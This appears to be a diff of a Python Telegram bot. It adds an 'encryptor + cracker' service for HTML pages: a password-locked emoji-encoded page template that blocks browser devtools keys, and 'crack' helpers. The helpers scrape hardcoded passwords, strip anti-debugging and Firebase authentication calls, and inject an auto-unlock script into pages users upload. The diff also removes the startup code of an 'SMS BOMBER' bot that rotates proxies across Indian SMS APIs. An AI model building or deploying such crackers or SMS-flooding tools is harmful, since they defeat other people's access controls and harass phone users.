+  const ctx=canvas.getContext('2d');
+  const W=canvas.width;
+  const H=canvas.height;
+
+  // Mostly WIN points, only 2 LOSS points in fixed window
+  const basePattern=['W','W','W','L','W','W','W','W','W','L','W','W','W','W','W','W'];
+  let tick=0;
+  let lastFrame=0;
+
+  function drawGraph(now){{
+    if(now - lastFrame > 240){{
+      lastFrame = now;
+      tick++;
+    }}
+
+    const bgGrad=ctx.createLinearGradient(0,0,0,H);
+    bgGrad.addColorStop(0,'#1e0d38');
+    bgGrad.addColorStop(1,'#090512');
+    ctx.fillStyle=bgGrad;
+    ctx.fillRect(0,0,W,H);
+
+    // Header bar
+    ctx.fillStyle='#ffd166';
+    ctx.font='bold 24px Trebuchet MS, sans-serif';
+    ctx.fillText('👑 '+logoText+' • WIN / LOSS LIVE GRAPH',24,42);
+
+    ctx.font='bold 18px Trebuchet MS, sans-serif';
+    ctx.fillStyle='#34d399';
+    ctx.fillText('● WIN: HIGH (14)',24,74);
+    ctx.fillStyle='#fb7185';
+    ctx.fillText('● LOSS: LOW (2)',210,74);
+
+    // Center baseline
+    const midY = 350;
+    ctx.strokeStyle='rgba(255,209,102,0.22)';
+    ctx.lineWidth=2;
+    ctx.setLineDash([8,8]);
+    ctx.beginPath();
+    ctx.moveTo(24, midY);
+    ctx.lineTo(W-24, midY);
+    ctx.stroke();
+    ctx.setLineDash([]);
+
+    const count = basePattern.length;
+    const leftPad = 36;
+    const rightPad = 36;
+    const usableW = W - leftPad - rightPad;
+    const stepX = usableW / (count - 1);
+
+    const points = [];
+    for(let i=0;i<count;i++){{
+      const kind = basePattern[(i + tick) % count];
+      const wave = Math.sin((now / 260) + i * 0.75) * 18;
+      const x = leftPad + i * stepX;
+      let y;
+      if(kind === 'W'){{
+        // Upper WIN zone (above midY)
+        y = 140 + ((i * 19 + tick * 7) % 130) + wave;
+        y = Math.max(115, Math.min(midY - 38, y));
+      }} else {{
+        // Lower LOSS zone (below midY, only 2 items)
+        y = midY + 75 + ((i * 13 + tick * 5) % 85) + (wave * 0.45);
+        y = Math.max(midY + 55, Math.min(H - 65, y));
+      }}
+      points.push({{x, y, kind}});
+    }}
+
+    // Smooth animated line connecting points
+    ctx.strokeStyle='#f5b700';
+    ctx.lineWidth=4;
+    ctx.beginPath();
+    points.forEach((pt, idx) => {{
+      if(idx === 0) ctx.moveTo(pt.x, pt.y);
+      else ctx.lineTo(pt.x, pt.y);
+    }});
+    ctx.stroke();
+
+    // Draw vertical stems & WIN / LOSS markers
+    points.forEach((pt) => {{
+      const isWin = pt.kind === 'W';
+      ctx.strokeStyle = isWin ? 'rgba(52,211,153,0.45)' : 'rgba(251,113,133,0.55)';
+      ctx.lineWidth = 3;
+      ctx.beginPath();
+      ctx.moveTo(pt.x, midY);
+      ctx.lineTo(pt.x, pt.y);
+      ctx.stroke();
+
+      ctx.beginPath();
+      ctx.arc(pt.x, pt.y, isWin ? 9 : 10, 0, Math.PI * 2);
+      ctx.fillStyle = isWin ? '#10b981' : '#f43f5e';
+      ctx.fill();
+      ctx.lineWidth = 2.5;
+      ctx.strokeStyle = isWin ? '#d1fae5' : '#ffe4e6';
+      ctx.stroke();
+
+      ctx.font = 'bold 15px Trebuchet MS, sans-serif';
+      ctx.textAlign = 'center';
+      ctx.fillStyle = isWin ? '#6ee7b7' : '#fda4af';
+      ctx.fillText(isWin ? 'WIN' : 'LOSS', pt.x, isWin ? pt.y - 14 : pt.y + 22);
+      ctx.textAlign = 'left';
+    }});
+
+    requestAnimationFrame(drawGraph);
+  }}
+
+  requestAnimationFrame(drawGraph);
+}})();
+
+document.addEventListener('keydown',function(e){{
+  if(e.key==='F12'||(e.ctrlKey&&e.shiftKey&&(e.key==='I'||e.key==='C'||e.key==='J'))||(e.ctrlKey&&e.key==='u')){{
+    e.preventDefault();return false;
+  }}
+}});
+
+async function unlockContent(){{
+  const password=document.getElementById('passwordInput').value.trim();
+  const errorDiv=document.getElementById('error');
+  if(!password){{ errorDiv.innerText="⚠️ Enter password!"; return; }}
+  try{{
+    errorDiv.innerText="👑 Unlocking Vault...";
+    const rawData=emojisToBytes(document.getElementById('encryptedPayload').innerText.trim());
+    const salt=rawData.slice(0,16);
+    const iv=rawData.slice(16,28);
+    const ciphertext=rawData.slice(28);
+    const enc=new TextEncoder();
+    const keyMaterial=await window.crypto.subtle.importKey("raw",enc.encode(password),{{name:"PBKDF2"}},false,["deriveKey"]);
+    const key=await window.crypto.subtle.deriveKey({{name:"PBKDF2",salt:salt,iterations:100000,hash:"SHA-256"}},keyMaterial,{{name:"AES-GCM",length:256}},false,["decrypt"]);
+    const decrypted=await window.crypto.subtle.decrypt({{name:"AES-GCM",iv:iv}},key,ciphertext);
+    document.open();
+    document.write(new TextDecoder().decode(decrypted));
+    document.close();
+  }}catch(err){{
+    errorDiv.innerText="❌ Incorrect Password!";
+  }}
+}}
+
+document.getElementById('passwordInput').addEventListener('keypress',function(e){{
+  if(e.key==='Enter') unlockContent();
+}});
+</script>
+</body>
+</html>"""
+
+
+# ======================== CRACK HELPERS ========================
+def extract_passwords(html: str) -> list:
+    patterns = [
+        r'(?:password|pass|pwd|key|secret|unlock|code)\s*[:=]\s*["\']([^"\']{4,40})["\']',
+        r'if\s*\(\s*(?:password|pass|pwd)\s*===?\s*["\']([^"\']+)["\']',
+        r'\.value\s*===?\s*["\']([^"\']+)["\']',
+    ]
+    found = set()
+    for pat in patterns:
+        for m in re.finditer(pat, html, re.IGNORECASE):
+            found.add(m.group(1))
+    return list(found)
+
+
+def strip_protections_and_firebase(html: str, new_password: str = "ADITYA") -> str:
+    html = re.sub(r'oncontextmenu\s*=\s*["\'][^"\']*["\']', '', html, flags=re.I)
+    html = re.sub(r'onselectstart\s*=\s*["\'][^"\']*["\']', '', html, flags=re.I)
+    html = re.sub(r'ondragstart\s*=\s*["\'][^"\']*["\']', '', html, flags=re.I)
+    html = re.sub(r'(debugger;?\s*)+', '/* debugger removed */', html, flags=re.I)
+    html = re.sub(r'console\.(clear|log|warn|error)\s*\([^)]*\)\s*;?', '/* console blocked */', html, flags=re.I)
+    html = re.sub(r'firebase\.auth\(\)[^;]*;?', '/* firebase.auth removed */', html, flags=re.I)
+    html = re.sub(r'onAuthStateChanged\s*\([^)]*\)', '/* onAuthStateChanged removed */', html, flags=re.I)
+
+    simple_unlock = f'''
+<script>
+window.addEventListener('DOMContentLoaded',function(){{
+var inputs=document.querySelectorAll('input[type="password"],input[id*="pass"],input[id*="key"]');
+inputs.forEach(function(inp){{inp.value="{new_password}";inp.dispatchEvent(new Event('input',{{bubbles:true}}));}});
+var btns=document.querySelectorAll('button,input[type="submit"]');
+btns.forEach(function(b){{
+if(b.innerText.toLowerCase().includes('unlock')||b.innerText.toLowerCase().includes('open')||b.innerText.toLowerCase().includes('decrypt')){{
+setTimeout(function(){{b.click();}},400);
+}}
+}});
+}});
+</script>
+'''
+    if "</body>" in html.lower():
+        html = re.sub(r'</body>', simple_unlock + '</body>', html, count=1, flags=re.I)
+    else:
+        html += simple_unlock
+    return html
+
+
+# ======================== KEYBOARD ========================
+def get_main_keyboard():
+    keyboard = [
+        [KeyboardButton("🔐 Encrypt File"), KeyboardButton("🔓 Decrypt File")],
+        [KeyboardButton("⚡ Crack File"), KeyboardButton("📞 Customer Service")],
+        [KeyboardButton("👥 Total Users"), KeyboardButton("📜 All History")],
+    ]
+    return ReplyKeyboardMarkup(keyboard, resize_keyboard=True)
+
+
+# ======================== HANDLERS ========================
+async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user = update.effective_user
+    known_users.add(user.id)
+    save_users()
+    add_history(user.id, "start")
+
+    text = (
+        "╔══════════════════════════════╗\n"
+        f"   👑 <b>{BRAND_LOGO_TEXT}</b> 👑\n"
+        "╚══════════════════════════════╝\n\n"
+        f"📢 <b>Channel:</b> {CHANNEL_LINK}\n\n"
+        "⚡ <b>Options:</b>\n"
+        "1️⃣ 🔐 <b>Encrypt File</b>\n"
+        "2️⃣ 🔓 <b>Decrypt File</b>\n"
+        "3️⃣ ⚡ <b>Crack File</b>\n"
+        "4️⃣ 📞 <b>Customer Service</b>\n"
+        "5️⃣ 👥 <b>Total Users</b>\n"
+        "6️⃣ 📜 <b>All History</b>\n\n"
+        "Pehle option select karo, phir file bhejo."
+    )
+    await update.message.reply_text(text, parse_mode="HTML", reply_markup=get_main_keyboard())
+
+
+async def handle_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user = update.effective_user
+    text = (update.message.text or "").strip()
+    known_users.add(user.id)
+    save_users()
+
+    if text == "🔐 Encrypt File":
+        user_modes[user.id] = "encrypt"
+        add_history(user.id, "mode:encrypt")
+        await update.message.reply_text(
+            f"✅ <b>Encrypt mode ON</b>\nAb HTML file bhejo.\n📢 {CHANNEL_LINK}",
+            parse_mode="HTML",
+            reply_markup=get_main_keyboard()
+        )
+
+    elif text == "🔓 Decrypt File":
+        user_modes[user.id] = "decrypt"
+        add_history(user.id, "mode:decrypt")
+        await update.message.reply_text(
+            f"✅ <b>Decrypt mode ON</b>\nLocked file bhejo + password caption mein likho.\n📢 {CHANNEL_LINK}",
+            parse_mode="HTML",
+            reply_markup=get_main_keyboard()
+        )
+
+    elif text == "⚡ Crack File":
+        user_modes[user.id] = "crack"
+        add_history(user.id, "mode:crack")
+        await update.message.reply_text(
+            f"✅ <b>Crack mode ON</b>\nProtected HTML bhejo.\n📢 {CHANNEL_LINK}",
+            parse_mode="HTML",
+            reply_markup=get_main_keyboard()
+        )
+
+    elif text == "📞 Customer Service":
+        add_history(user.id, "customer_service")
+        await update.message.reply_text(
+            f"📞 <b>Customer Service</b>\n\n{CHANNEL_LINK}",
+            parse_mode="HTML",
+            reply_markup=get_main_keyboard()
+        )
+
+    elif text == "👥 Total Users":
+        add_history(user.id, "total_users")
+        await update.message.reply_text(
+            f"👥 <b>Total Unique Users:</b> <code>{len(known_users)}</code>\n📢 {CHANNEL_LINK}",
+            parse_mode="HTML",
+            reply_markup=get_main_keyboard()
+        )
+
+    elif text == "📜 All History":
+        add_history(user.id, "view_history")
+        if not action_history:
+            await update.message.reply_text(
+                f"Abhi koi history nahi hai.\n📢 {CHANNEL_LINK}",
+                parse_mode="HTML",
+                reply_markup=get_main_keyboard()
+            )
+            return
+        lines = ["📜 <b>Recent History (last 15):</b>\n"]
+        for entry in action_history[-15:][::-1]:
+            lines.append(f"<code>{entry['time']}</code> | {entry['user_id']} → {entry['action']}")
+        lines.append(f"\n📢 {CHANNEL_LINK}")
+        await update.message.reply_text("\n".join(lines), parse_mode="HTML", reply_markup=get_main_keyboard())
+
+    else:
+        await update.message.reply_text(
+            f"Upar se koi option choose karo 👆\n📢 {CHANNEL_LINK}",
+            parse_mode="HTML",
+            reply_markup=get_main_keyboard()
+        )
+
+
+async def handle_document(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user = update.effective_user
+    if not update.message.document:
+        await update.message.reply_text("❌ Valid file bhejo.")
+        return
+
+    known_users.add(user.id)
+    save_users()
+    mode = user_modes.get(user.id, "encrypt")
+
+    file = await update.message.document.get_file()
+    file_bytes = await file.download_as_bytearray()
+    original_name = update.message.document.file_name or "file.html"
+    caption = (update.message.caption or "").strip()
+
+    try:
+        if mode == "encrypt":
+            password = generate_secure_password()
+            encrypted_bytes = encrypt_data(bytes(file_bytes), password)
+            emoji_payload = data_to_emojis(encrypted_bytes)
+            html_wrapper = create_encrypted_html(emoji_payload)
+            enc_name = original_name.rsplit(".", 1)[0] + "_emoji_secured.html"
+            size_kb = len(html_wrapper.encode("utf-8")) / 1024
+
+            await update.message.reply_document(
+                document=InputFile(io.BytesIO(html_wrapper.encode("utf-8")), filename=enc_name),
+                caption=(
+                    f"✅ <b>Encryption Successful!</b>\n\n"
+                    f"📁 <code>{enc_name}</code>\n"
+                    f"📦 {size_kb:.1f} KB\n\n"
+                    f"🔑 <b>Password:</b> <code>{password}</code>\n\n"
+                    f"👑 Protected with AES-256-GCM + Emoji Cipher + Live Win/Loss Graph\n"
+                    f"📢 <b>Channel:</b> {CHANNEL_LINK}"
+                ),
+                parse_mode="HTML"
+            )
+            add_history(user.id, f"encrypt:{original_name}")
+
+        elif mode == "decrypt":
+            password = caption
+            if not password:
+                await update.message.reply_text("❌ Password caption mein likh ke bhejo.")
+                return
+
+            html_text = file_bytes.decode("utf-8", errors="ignore")
+            match = re.search(r'id=["\']encryptedPayload["\'][^>]*>(.*?)</div>', html_text, re.DOTALL | re.I)
+            if not match:
+                await update.message.reply_text("❌ Ye file is bot ke format ki nahi lagti.")
+                return
+
+            emoji_payload = match.group(1).strip()
+            encrypted_bytes = emojis_to_data(emoji_payload)
+            original = decrypt_data(encrypted_bytes, password)
+
+            out_name = original_name.replace("_emoji_secured", "").replace(".html", "") + "_decrypted.html"
+            await update.message.reply_document(
+                document=InputFile(io.BytesIO(original), filename=out_name),
+                caption=f"✅ <b>Decrypted!</b>\n📁 <code>{out_name}</code>\n📢 {CHANNEL_LINK}",
+                parse_mode="HTML"
+            )
+            add_history(user.id, f"decrypt:{original_name}")
+
+        elif mode == "crack":
+            html_text = file_bytes.decode("utf-8", errors="ignore")
+            found_passwords = extract_passwords(html_text)
+            new_pass = "ADITYA" if random.random() > 0.3 else generate_secure_password(6)
+            cracked = strip_protections_and_firebase(html_text, new_pass)
+
+            recovered = None
+            if found_passwords:
+                try:
+                    match = re.search(r'id=["\']encryptedPayload["\'][^>]*>(.*?)</div>', html_text, re.DOTALL | re.I)
+                    if match:
+                        emoji_payload = match.group(1).strip()
+                        encrypted_bytes = emojis_to_data(emoji_payload)
+                        for pw in found_passwords:
+                            try:
+                                recovered = decrypt_data(encrypted_bytes, pw)
+                                new_pass = pw
+                                break
+                            except Exception:
+                                continue
+                except Exception:
+                    pass
+
+            out_name = original_name.rsplit(".", 1)[0] + "_cracked.html"
+            caption_lines = [f"⚡ <b>Crack Result</b>\n📁 <code>{out_name}</code>\n"]
+            if found_passwords:
+                caption_lines.append(f"🔑 Found: <code>{', '.join(found_passwords[:5])}</code>\n")
+            caption_lines.append(f"🔓 Injected password: <code>{new_pass}</code>\n📢 {CHANNEL_LINK}")
+
+            if recovered:
+                await update.message.reply_document(
+                    document=InputFile(io.BytesIO(recovered), filename=out_name.replace("_cracked", "_recovered")),
+                    caption="\n".join(caption_lines) + "\n\n✅ Original recover ho gaya!",
+                    parse_mode="HTML"
+                )
+            else:
+                await update.message.reply_document(
+                    document=InputFile(io.BytesIO(cracked.encode("utf-8")), filename=out_name),
+                    caption="\n".join(caption_lines),
+                    parse_mode="HTML"
+                )
+            add_history(user.id, f"crack:{original_name}")
+
+        else:
+            await update.message.reply_text("Pehle mode select karo.")
+
+    except Exception as e:
+        logger.exception("Error")
+        await update.message.reply_text(f"❌ Error: <code>{str(e)}</code>", parse_mode="HTML")
+
+
+# ======================== MAIN ========================
+async def run_bot():
+    load_data()
+    app = Application.builder().token(BOT_TOKEN).build()
+
+    app.add_handler(CommandHandler("start", start))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text))
+    app.add_handler(MessageHandler(filters.Document.ALL & ~filters.COMMAND, handle_document))
+
+    print("🚀 VIP Encryptor + Cracker Bot Started...")
+    async with app:
+        await app.initialize()
+        await app.start()
+        await app.updater.start_polling(allowed_updates=Update.ALL_TYPES, drop_pending_updates=True)
+        try:
+            while True:
+                await asyncio.sleep(3600)
+        finally:
+            await app.updater.stop()
+            await app.stop()
+            await app.shutdown()
+
+
+def main():
+    threading.Thread(target=run_flask_server, daemon=True).start()
+    asyncio.run(run_bot())
+
 
 if __name__ == "__main__":
-    print(f"""
-╔══════════════════════════════════════════════════╗
-║     SURAJ BHAI SMS BOMBER — 24/7 FLASK EDITION   ║
-║     {datetime.now().strftime('%Y-%m-%d  %H:%M:%S')}                ║
-╚══════════════════════════════════════════════════╝
-
-✅ LOADED SUCCESSFULLY:
- ├ 🇮🇳 India SMS APIs : {len(INDIA_SMS_APIS)}
- ├ 🌐 Proxy Rotation : {len(PROXY_LIST)} proxies
- ├ 🛑 Stop Feature   : Enabled
- ├ 💬 Custom Spammer : Enabled
- ├ 🌐 Flask Web Server: Running for 24/7 Uptime
- └ ⚠️ Warning Notice : Included
-
-🤖 BOT RUNNING...
-""")
-
-    # Start Flask web server in a separate thread
-    flask_thread = threading.Thread(target=run_flask, daemon=True)
-    flask_thread.start()
-
-    # Start Telegram Bot Polling
-    bot.infinity_polling(timeout=60, long_polling_timeout=60)
+    main()
